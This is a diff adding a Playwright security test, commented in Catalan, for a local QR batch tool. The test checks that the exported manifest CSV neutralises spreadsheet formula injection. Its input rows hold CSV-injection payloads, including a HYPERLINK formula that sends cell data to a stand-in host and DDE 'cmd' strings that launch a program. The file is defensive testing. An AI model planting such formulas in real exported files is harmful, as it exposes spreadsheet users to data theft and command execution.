@@ -1,0 +1,63 @@
+// Seguretat i privacitat de les eines que treballen dins del navegador. Totes les dades són inventades.
+const { test, expect } = require('@playwright/test');
+const fs = require('fs');
+
+const ORIGIN = 'http://127.0.0.1:18640';
+
+// Talla qualsevol petició a un altre domini i la registra.
+async function isolate(page) {
+  const external = [];
+  await page.route(url => !url.href.startsWith(ORIGIN) && !/^(blob|data):$/.test(url.protocol), route => {
+    external.push(route.request().url());
+    return route.abort();
+  });
+  return external;
+}
+
+async function openBatch(page, name, content) {
+  await page.goto('/eines/qr-local/index.html');
+  await page.locator('[data-tab="batch"]').click();
+  await page.setInputFiles('#batchFile', { name, mimeType: 'application/octet-stream', buffer: Buffer.from(content) });
+}
+
+async function manifest(page) {
+  const [download] = await Promise.all([page.waitForEvent('download'), page.locator('#generateBatch').click()]);
+  const zip = fs.readFileSync(await download.path()).toString('base64');
+  return page.evaluate(async data => {
+    const file = (await window.JSZip.loadAsync(data, { base64: true })).file(/manifest\.csv$/)[0];
+    return file.async('text');
+  }, zip);
+}
+
+// Llig un CSV com un full de càlcul que usa `separator` (Excel en castellà o valencià usa el punt i coma).
+function cells(csv, separator) {
+  const out = [];
+  let cell = '', quoted = false, start = true;
+  for (let i = 0; i < csv.length; i++) {
+    const char = csv[i];
+    if (quoted) {
+      if (char === '"' && csv[i + 1] === '"') { cell += '"'; i++; } else if (char === '"') quoted = false; else cell += char;
+    } else if (char === '"' && start) { quoted = true; start = false; }
+    else if (char === separator || char === '\n' || char === '\r') { out.push(cell); cell = ''; start = true; }
+    else { cell += char; start = false; }
+  }
+  return out.concat(cell);
+}
+
+test.describe('QR Local', () => {
+  test('el manifest del lot no conté fórmules de full de càlcul', async ({ page }) => {
+    await isolate(page);
+    const rows = ['=HYPERLINK("http://evil.test/?"&A1,"obri")', "+cmd|' /C calc'!A0", '-1+1', '@SUM(1)',
+      "text;=cmd|' /C calc'!A0", 'text\n=1+1', 'text;"=1+1"', '+34 600 000 000', 'https://exemple.test/?a=1'];
+    await openBatch(page, 'lot.csv', 'Contingut\n' + rows.map(row => `"${row.replace(/"/g, '""')}"`).join('\n'));
+    await expect(page.locator('#batchInfo')).toContainText('9 filas');
+    const csv = await manifest(page);
+    for (const separator of [',', ';', '\t']) {
+      const formulas = cells(csv.replace(/^\uFEFF/, ''), separator).filter(cell => /^\s*[=+\-@]/.test(cell) && !/^[+-]?[\d .,]+$/.test(cell));
+      expect(formulas, `separador ${JSON.stringify(separator)}`).toEqual([]);
+    }
+    // Els telèfons i les adreces es conserven tal com són.
+    expect(csv).toContain(',+34 600 000 000\r\n');
+    expect(csv).toContain(',https://exemple.test/?a=1');
+  });
+});
